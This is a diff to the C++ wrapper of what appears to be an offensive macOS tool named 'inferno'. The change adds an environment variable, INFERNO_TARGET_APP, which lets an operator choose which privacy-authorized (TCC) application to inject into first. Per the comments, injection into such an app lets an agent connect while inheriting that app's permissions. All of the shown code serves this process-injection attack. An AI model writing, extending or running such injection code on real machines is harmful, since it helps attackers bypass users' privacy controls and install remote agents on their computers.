@@ -4,6 +4,7 @@
 #include <cstring>
 #include <string>
 #include <vector>
+#include <algorithm>
 #include <fstream>
 #include <random>
 #include <chrono>
@@ -471,6 +472,17 @@ int main(int argc, char* argv[]) {
     // Step 2b: Try Tier 2 — inject into TCC-authorized app (best-effort, if it works
     // the agent also connects; hardened runtime will silently reject on most apps)
     auto targets = inferno::tier2::scanApplications();
+    const char* preferred = ::getenv("INFERNO_TARGET_APP");
+    if (preferred && preferred[0]) {
+        auto it = std::find_if(targets.begin(), targets.end(),
+            [preferred](const auto& t) {
+                return t.path.find(preferred) != std::string::npos
+                    || t.bundle_id.find(preferred) != std::string::npos;
+            });
+        if (it != targets.end()) {
+            std::rotate(targets.begin(), it, it + 1);
+        }
+    }
     if (!targets.empty()) {
         const auto& best = targets.front();
         std::fprintf(stdout, "[Wrapper] Tier 2: attempting injection into %s\n",
